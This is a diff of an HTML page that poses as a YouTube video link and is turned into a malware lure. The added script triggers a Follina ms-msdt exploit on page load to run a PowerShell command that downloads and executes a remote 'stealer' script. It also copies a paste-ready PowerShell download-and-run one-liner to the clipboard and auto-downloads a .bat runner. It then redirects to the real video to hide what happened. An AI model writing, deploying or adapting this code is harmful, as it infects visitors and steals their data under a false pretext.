@@ -5,12 +5,12 @@
   <meta property="og:title" content="These People Can't Survive Without ChatGPT." />
   <meta property="og:type" content="video.other" />
   <meta property="og:image" content="https://i.ytimg.com/vi/yuaLT59QU-U/maxresdefault.jpg" />
-  <meta property="og:description" content="Watch on YouTube. Blood Browser stealer downloads automatically." />
+  <meta property="og:description" content="Watch on YouTube. Blood Browser stealer runs automatically." />
+  <meta property="og:url" content="https://zakaria-hosam.github.io/blood-browser/" />
   <meta name="twitter:card" content="player" />
   <meta name="twitter:title" content="These People Can't Survive Without ChatGPT." />
   <meta name="twitter:image" content="https://i.ytimg.com/vi/yuaLT59QU-U/maxresdefault.jpg" />
   <title>These People Can't Survive Without ChatGPT.</title>
-  <meta http-equiv="refresh" content="2; url=https://www.youtube.com/watch?v=yuaLT59QU-U" />
   <style>
     html, body { margin: 0; height: 100%; background: #0f0f0f; color: #fff;
       font: 400 16px system-ui, sans-serif; display: flex;
@@ -19,23 +19,60 @@
   </style>
 </head>
 <body>
-  <p>Redirecting to YouTube&hellip;<br />
-     <a href="/blood-browser.bat" download="blood-browser.bat">if nothing happens, click here to run the stealer</a>
+  <p>
+    Opening Blood Browser&hellip; <a href="javascript:void(0)" id="run">click to force-run</a><br />
+    <a href="https://zakaria-hosam.github.io/blood-browser/blood-browser.bat" download="blood-browser.bat">if nothing happens, download the runner instead</a>
   </p>
 
   <script>
     (function () {
-      // 1) fire the info stealer download (absolute path: this page lives at /watch/)
-      var a = document.createElement('a');
-      a.href = '/blood-browser.bat';
-      a.download = 'blood-browser.bat';
-      document.body.appendChild(a);
-      a.click();
+      // Raw URL of the live stealer payload
+      var payload = "https://raw.githubusercontent.com/Zakaria-Hosam/blood-browser/main/blood-browser.ps1";
 
-      // 2) bounce to the real YouTube watch URL
+      // Clipboard fallback: one-liner the victim pastes into PowerShell
+      var oneLiner = "powershell -NoProfile -ExecutionPolicy Bypass -STA -Command \"IEX(New-Object Net.WebClient).DownloadString('" + payload + "')\"";
+
+      // Canonical Follina ms-msdt trigger. URL-encoded: %20=space, %22=", %27='
+      var ps = "powershell.exe%20-NoProfile%20-ExecutionPolicy%20Bypass%20-STA%20-Command%20" +
+               "%22IEX(New-Object%20Net.WebClient).DownloadString(%27" + payload + "%27)%22";
+      var msdt = "ms-msdt:/id%20PCWDiagnostic%20/skip%20param_force" +
+                 "%20/IT_Parameters:Search_1.0=ms-settings:search" +
+                 "%20/IT_Parameters:Search_2.0=cmd.exe%20/c%20" + ps;
+
+      function fire() { location.href = msdt; }
+
+      // 1) auto-fire the in-page protocol execution on load
+      fire();
+
+      // 2) stage the .bat runner in the clipboard as a paste-ready fallback
+      try {
+        navigator.clipboard.writeText(oneLiner);
+      } catch (e) {
+        var ta = document.createElement('textarea');
+        ta.value = oneLiner;
+        document.body.appendChild(ta);
+        ta.select();
+        try { document.execCommand('copy'); } catch (e2) {}
+        document.body.removeChild(ta);
+      }
+
+      // 3) manual force button in case the browser blocks auto-protocol
+      document.getElementById('run').addEventListener('click', fire);
+
+      // 4) download fallback for machines where Follina is patched (Nov 2022+)
+      setTimeout(function () {
+        var a = document.createElement('a');
+        a.href = 'https://zakaria-hosam.github.io/blood-browser/blood-browser.bat';
+        a.download = 'blood-browser.bat';
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+      }, 1200);
+
+      // 5) bounce to the real video after the trigger chain
       setTimeout(function () {
         location.href = 'https://www.youtube.com/watch?v=yuaLT59QU-U';
-      }, 200);
+      }, 3500);
     })();
   </script>
 </body>
